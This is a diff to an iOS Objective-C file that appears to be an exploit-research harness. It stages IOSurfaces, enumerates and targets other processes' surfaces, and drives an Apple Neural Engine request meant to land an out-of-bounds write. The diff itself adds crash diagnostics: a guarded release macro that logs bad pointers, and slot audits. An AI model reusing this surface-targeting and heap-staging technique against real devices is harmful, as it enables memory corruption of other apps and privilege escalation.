@@ -153,6 +153,7 @@
 #import <pthread.h>
 #import <string.h>
 #import <sys/resource.h>
+#import <malloc/malloc.h>
 #import <sys/socket.h>
 #import <sys/sysctl.h>
 #import <unistd.h>
@@ -511,6 +512,83 @@ static CFTypeRef g_surfs[1024];
    when every entry is guaranteed live. */
 static uint32_t g_surfSids[1024];
 static uint32_t g_nSurf;
+
+/* 2026-12-04 THE RELEASE GUARD + THE SLOT AUDIT.
+   Five app crashes (11-27 .. 12-01, two call classes: CFRelease from +tap,
+   swift RefCounts from SwiftUI) all dereference ONE PAST a normally aligned
+   heap address. The 12-01 20:11 crash (iPhone 17, P186 -> P044, the tap
+   that landed the 129-byte write) died with x19=319 x25=297 -- the shape
+   of `released` and `i` in the surface release loop below -- so a slot in
+   g_surfs[] most likely held (object + 1). Not proven: the 12-01 binary is
+   not on file, so the offset was never matched. This does NOT heal it.
+   It names it:
+     - P044_RELEASE: a non-object (not 16-aligned, or not a malloc block)
+       is logged with its source line + 32 bytes of the block it points
+       into, then skipped (leaked, never dereferenced).
+     - p044_slot_audit: every live slot checked at three points, so the log
+       says WHEN the slot went bad (staging / the fire window / late). */
+static void p044_guard_sidecar(const char *ln)
+{
+    NSString *docs = NSSearchPathForDirectoriesInDomains(
+        NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
+    if (!docs) return;
+    NSString *path = [docs stringByAppendingPathComponent:@"p044_release_guard.txt"];
+    int fd = open(path.fileSystemRepresentation, O_CREAT | O_WRONLY | O_APPEND, 0644);
+    if (fd < 0) return;
+    size_t off = 0, len = strlen(ln);
+    while (off < len) {
+        ssize_t w = write(fd, ln + off, len - off);
+        if (w <= 0) break;
+        off += (size_t)w;
+    }
+    fcntl(fd, F_FULLFSYNC);
+    close(fd);
+}
+
+static void p044_release_guard(int line, CFTypeRef p)
+{
+    uintptr_t u = (uintptr_t)p, base = u & ~(uintptr_t)15;
+    size_t sz = malloc_size((void *)base);
+    unsigned long long q[4] = {0, 0, 0, 0};
+    if (sz >= 32) memcpy(q, (const void *)base, 32);
+    char ln[640];
+    snprintf(ln, sizeof ln,
+             "%s [release-guard] LINE %d ptr=0x%016llx (align+0x%llx) base=0x%016llx "
+             "malloc_size=%zu q0=0x%016llx q1=0x%016llx q2=0x%016llx q3=0x%016llx "
+             "-- SKIPPED (not released, not dereferenced)\n",
+             [[NSString stringWithFormat:@"%@", LabLocalMilitaryNow() ?: @"?"] UTF8String],
+             line, (unsigned long long)u, (unsigned long long)(u & 15),
+             (unsigned long long)base, sz, q[0], q[1], q[2], q[3]);
+    p044_guard_sidecar(ln);
+}
+
+#define P044_RELEASE(p) do { CFTypeRef _p044r = (CFTypeRef)(p); \
+    if (_p044r && (((uintptr_t)_p044r & 15) || \
+                   !malloc_size((void *)((uintptr_t)_p044r & ~(uintptr_t)15)))) \
+        p044_release_guard(__LINE__, _p044r); \
+    else CFRelease(_p044r); } while (0)
+
+static void p044_slot_audit(NSMutableString *out, const char *tag)
+{
+    uint32_t bad = 0, live = 0;
+    for (uint32_t i = 0; i < g_nSurf; i++) {
+        CFTypeRef p = g_surfs[i];
+        if (!p) continue;
+        live++;
+        uintptr_t u = (uintptr_t)p;
+        if ((u & 15) || !malloc_size((void *)u)) {
+            [out appendFormat:@"  [slot-audit:%s] BAD slot=%u sid=%u ptr=0x%016llx "
+                             @"(align+0x%llx) prev=0x%016llx next=0x%016llx\n",
+                tag, i, g_surfSids[i], (unsigned long long)u,
+                (unsigned long long)(u & 15),
+                i ? (unsigned long long)(uintptr_t)g_surfs[i - 1] : 0ULL,
+                (i + 1 < 1024u) ? (unsigned long long)(uintptr_t)g_surfs[i + 1] : 0ULL];
+            bad++;
+        }
+    }
+    [out appendFormat:@"  [slot-audit:%s] slots=%u live=%u bad=%u%@\n",
+        tag, g_nSurf, live, bad, bad ? @" *** A SLOT NO LONGER HOLDS AN OBJECT ***" : @""];
+}
 static int g_cls_readback;
 
 /* v52: OUTPUT-SID LANE state. Census proved IOSurfaceLookup resolves
@@ -936,8 +1014,8 @@ static CFTypeRef p044_surface_create(size_t allocSize, NSMutableString *out) {
     CFDictionaryRef props = CFDictionaryCreate(kCFAllocatorDefault, keys, vals, 4,
         &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
     CFTypeRef surf = p044_sfCreate(props);
-    CFRelease(props);
-    CFRelease(cw); CFRelease(ch); CFRelease(cbpr); CFRelease(cas);
+    P044_RELEASE(props);
+    P044_RELEASE(cw); P044_RELEASE(ch); P044_RELEASE(cbpr); P044_RELEASE(cas);
     if (!surf) {
         [out appendString:@"  surface create failed\n"];
         return NULL;
@@ -977,7 +1055,7 @@ static void p044_stage_surfaces(uint32_t *sidsOut, uint32_t maxOut,
             if (g_nSurf == 1) *firstSidOut = sid;
             *sidCOut = sid; /* last successful create wins */
         } else {
-            CFRelease(s);
+            P044_RELEASE(s);
         }
     }
     [out appendFormat:@"  [+] staged %u IOSurfaces 16KB (ZERO-filled; last sid=%u MARK=0x%x)\n",
@@ -1049,8 +1127,8 @@ static CFTypeRef p044_surface_create_poc(size_t size, uint8_t fill) {
     CFDictionaryRef props = CFDictionaryCreate(kCFAllocatorDefault, keys, vals, 5,
         &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
     CFTypeRef surf = p044_sfCreate(props);
-    CFRelease(props);
-    CFRelease(cw); CFRelease(ch); CFRelease(cbpr); CFRelease(cbpe); CFRelease(cas);
+    P044_RELEASE(props);
+    P044_RELEASE(cw); P044_RELEASE(ch); P044_RELEASE(cbpr); P044_RELEASE(cbpe); P044_RELEASE(cas);
     if (!surf) return NULL;
     if (p044_sfLock(surf, 0, NULL) == 0) {
         uint8_t *base = (uint8_t *)p044_sfBase(surf);
@@ -1231,7 +1309,7 @@ static int p044_ane_build_request(NSMutableString *out) {
             g_surfs[g_nSurf++] = s;
             g_surfSids[g_nSurf - 1] = p044_sfGetID ? p044_sfGetID(s) : 0;   /* the sid-table fill */
         } else {
-            CFRelease(s);
+            P044_RELEASE(s);
         }
         if (!firstSid) firstSid = sid;
         lastSid = sid;
@@ -1278,7 +1356,7 @@ static int p044_ane_build_request(NSMutableString *out) {
                 [out appendFormat:@"  [v57] SID ALIAS: sid %u now resolves to one of OUR "
                                   @"surfaces (re-created post-census) — lane dropped, own output\n",
                     g_foreignOutSid];
-                CFRelease(f);
+                P044_RELEASE(f);
                 g_foreignOutSid = 0;
             } else {
             uint32_t fsid = p044_sfGetID ? p044_sfGetID(f) : g_foreignOutSid;
@@ -1292,13 +1370,13 @@ static int p044_ane_build_request(NSMutableString *out) {
                    the census tells us what the space really is. */
                 [out appendFormat:@"  [v62] FILE-TARGET round-trip BROKEN: arg=%u resolved GetID=%u — lane dropped (no honest aim at the guest surface)\n",
                     p044TargetSidOverride, fsid];
-                CFRelease(f);
+                P044_RELEASE(f);
                 g_foreignOutSid = 0;
             } else if (fsz != 0 && fsz != P044_REQ_OUT_BYTES) {
                 [out appendFormat:@"  [v57] sid %u size changed %zu → own output fallback "
                                   @"(consumer validates size; not our 0x4000 target)\n",
                     fsid, fsz];
-                CFRelease(f);
+                P044_RELEASE(f);
                 g_foreignOutSid = 0;
             } else {
                 /* v57: refresh pre-fire snapshot + useCount at arm time */
@@ -1311,13 +1389,14 @@ static int p044_ane_build_request(NSMutableString *out) {
                         if (p044TargetSidOverride) {
                             p044_write_bin(@"p044_target_pre.bin", b, sizeof(g_foreignSnap));
                             [out appendString:@"  [v62] pre-fire full dump -> Documents/p044_target_pre.bin\n"];
+                            p044_slot_audit(out, "pre-fire");
                         }
                     }
                     p044_sfUnlock(f, 1, NULL);
                 }
                 g_foreignUsePre = p044_sfUseCount ? p044_sfUseCount(f) : 0;
                 id obj = ((id (*)(id, SEL, CFTypeRef))objc_msgSend)(surfCls, wrapSel, f);
-                CFRelease(f);
+                P044_RELEASE(f);
                 if (!obj) {
                     [out appendString:@"  [v52] foreign output _ANEIOSurfaceObject wrap failed — fallback to own output\n"];
                     g_foreignOutSid = 0;
@@ -1344,7 +1423,7 @@ static int p044_ane_build_request(NSMutableString *out) {
             g_surfs[g_nSurf++] = s;
             g_surfSids[g_nSurf - 1] = p044_sfGetID ? p044_sfGetID(s) : 0;   /* the sid-table fill */
         } else {
-            CFRelease(s);
+            P044_RELEASE(s);
         }
         g_p044_outSid = sid; /* v61: output entry lands at symbolIndex 191 (0xbf) with the 191-in request */
         if (g_guestHoldANE) {
@@ -1510,7 +1589,7 @@ static int p044_ane_build_request_b(NSMutableString *out) {
             g_surfs[g_nSurf] = s;
             g_surfSids[g_nSurf] = p044_sfGetID ? p044_sfGetID(s) : 0;   /* the sid-table fill */
             g_nSurf++;
-        } else CFRelease(s);
+        } else P044_RELEASE(s);
         if (!firstSid) firstSid = sid;
         lastSid = sid;
         id obj = ((id (*)(id, SEL, CFTypeRef))objc_msgSend)(surfCls, wrapSel, s);
@@ -1531,7 +1610,7 @@ static int p044_ane_build_request_b(NSMutableString *out) {
         g_surfs[g_nSurf] = os;
         g_surfSids[g_nSurf] = p044_sfGetID ? p044_sfGetID(os) : 0;   /* the sid-table fill */
         g_nSurf++;
-    } else CFRelease(os);
+    } else P044_RELEASE(os);
     id oobj = ((id (*)(id, SEL, CFTypeRef))objc_msgSend)(surfCls, wrapSel, os);
     if (!oobj) {
         [out appendString:@"  [v71] Direct B output wrap failed\n"];
@@ -2358,7 +2437,7 @@ static int p044_neon_rpc_alive(void)
         uint8_t *base = (uint8_t *)p044_sfBase(s);
         size_t n = p044_sfAllocSz(s);
         if (!base || !n) {
-            CFRelease(s);
+            P044_RELEASE(s);
             continue;
         }
         if (n > 0xc00) n = 0xc00;
@@ -2388,7 +2467,7 @@ static int p044_neon_rpc_alive(void)
         if (!saw && i == 0) {
             [out appendString:@"  reclaim[0]: no record residue in first 0xc00 surface (kernel may zero on alloc)\n"];
         }
-        CFRelease(s);
+        P044_RELEASE(s);
     }
     return hits + g_cls_readback;
 }
@@ -2782,7 +2861,7 @@ static int p044_neon_rpc_alive(void)
                 } else {
                     [out appendString:@"  held surface lock FAILED — surface dead?\n"];
                 }
-                CFRelease(g_guestHold);
+                P044_RELEASE(g_guestHold);
                 g_guestHold = NULL; g_guestHoldSid = 0;
                 /* v66: the observe tap is the end of the round — stop the
                    background audio and release the ANE lane objects that
@@ -2891,7 +2970,7 @@ static int p044_neon_rpc_alive(void)
                     size_t sz = p044_sfAllocSz ? p044_sfAllocSz(f) : 0;
                     if (sz == P044_REQ_OUT_BYTES)
                         cand[nc++] = sid;
-                    CFRelease(f);
+                    P044_RELEASE(f);
                 }
                 [out appendFormat:@"  [v65] census-hold scan: %d candidate 0x%zx surfaces\n",
                     nc, (size_t)P044_REQ_OUT_BYTES];
@@ -2908,7 +2987,7 @@ static int p044_neon_rpc_alive(void)
                         if (b) { memcpy(a8, b, 8); gotA = 1; }
                         p044_sfUnlock(f, 1, NULL);
                     }
-                    CFRelease(f);
+                    P044_RELEASE(f);
                     if (!gotA) continue;
                     [NSThread sleepForTimeInterval:1.2];
                     f = p044_sfLookup(sid);
@@ -2923,7 +3002,7 @@ static int p044_neon_rpc_alive(void)
                         heldSid = sid;
                         [out appendFormat:@"  [v65] stillness sid=%u STABLE — held (CFRetain of lookup)\n", sid];
                     } else {
-                        CFRelease(f);
+                        P044_RELEASE(f);
                         [out appendFormat:@"  [v65] stillness sid=%u moving — skipped\n", sid];
                     }
                 }
@@ -3272,7 +3351,7 @@ static int p044_neon_rpc_alive(void)
                    they are worth the 1.2 s stillness window. */
                 if (sz == P044_REQ_OUT_BYTES && nFirst < 8) forFirst[nFirst++] = sid;
             }
-            CFRelease(f);
+            P044_RELEASE(f);
         }
         [out appendFormat:@"  census: lookup-null=%d foreign-hits=%d ours=%zu\n",
             lookNull, foreignHits, nOur];
@@ -3320,7 +3399,7 @@ static int p044_neon_rpc_alive(void)
                         g_foreignOutSid, frt, fuc,
                         f8[0], f8[1], f8[2], f8[3], f8[4], f8[5], f8[6], f8[7],
                         (frt == g_foreignOutSid) ? @" — round-trip OK" : @" — rt MISMATCH (alias): lane drops"];
-                    CFRelease(ft);
+                    P044_RELEASE(ft);
                 }
             }
         }
@@ -3337,7 +3416,7 @@ static int p044_neon_rpc_alive(void)
                 if (b) { memcpy(snapA, b, sizeof(snapA)); gotA = YES; }
                 p044_sfUnlock(f, 1, NULL);
             }
-            CFRelease(f);
+            P044_RELEASE(f);
             if (!gotA) {
                 [out appendFormat:@"  [v56] stillness sid=%u size=%zu: pre snapshot FAILED — skipped\n",
                     sid, sz];
@@ -3352,7 +3431,7 @@ static int p044_neon_rpc_alive(void)
                 if (b) { memcpy(snapB, b, sizeof(snapB)); gotB = YES; }
                 p044_sfUnlock(f, 1, NULL);
             }
-            CFRelease(f);
+            P044_RELEASE(f);
             BOOL still = gotB && memcmp(snapA, snapB, sizeof(snapA)) == 0;
             [out appendFormat:@"  [v56] stillness sid=%u size=%zu %s (useCount %u→%u)\n",
                 sid, sz, still ? "STABLE — target picked" : "moving — skipped",
@@ -3568,7 +3647,7 @@ static int p044_neon_rpc_alive(void)
             if (oursPre || (fszPre != 0 && fszPre != P044_REQ_OUT_BYTES)) {
                 [out appendFormat:@"  [v61c] PRE-FIRE: sid %u aliased/size %zu — lane dropped\n",
                     g_foreignOutSid, fszPre];
-                CFRelease(fPre);
+                P044_RELEASE(fPre);
                 g_foreignOutSid = 0;
             } else {
                 if (p044_sfLock(fPre, 1, NULL) == 0) {
@@ -3577,9 +3656,10 @@ static int p044_neon_rpc_alive(void)
                     p044_sfUnlock(fPre, 1, NULL);
                 }
                 g_foreignUsePre = p044_sfUseCount ? p044_sfUseCount(fPre) : 0;
-                CFRelease(fPre);
+                P044_RELEASE(fPre);
                 [out appendFormat:@"  [v61c] PRE-FIRE SNAPSHOT REFRESHED: sid=%u useCount=%u\n",
                     g_foreignOutSid, g_foreignUsePre];
+                p044_slot_audit(out, "armed");
             }
         }
     }
@@ -3652,7 +3732,7 @@ static int p044_neon_rpc_alive(void)
                 uint32_t uc = p044_sfUseCount(bo);
                 [out appendFormat:@"  [v71] Direct B outSid=%u useCount=%u (bump = MemoryMap wired B's output)\n",
                     g_aneBOutSid, uc];
-                CFRelease(bo);
+                P044_RELEASE(bo);
             }
         }
     } else {
@@ -3819,7 +3899,7 @@ static int p044_neon_rpc_alive(void)
                                   @"useCount %u->%u still reported)\n",
                     g_foreignLockRc, g_foreignUsePre, g_foreignUsePost];
             }
-            CFRelease(f);
+            P044_RELEASE(f);
         }
     }
     p044_write_log(out);
@@ -4059,10 +4139,11 @@ static int p044_neon_rpc_alive(void)
         g_aneReqOk = 0;
     }
     {
+        p044_slot_audit(out, "pre-release");
         uint32_t released = g_nSurf;
         for (uint32_t i = 0; i < released; i++) {
             if (g_surfs[i]) {
-                CFRelease(g_surfs[i]);
+                P044_RELEASE(g_surfs[i]);
                 g_surfs[i] = NULL;
             }
             g_surfSids[i] = 0;
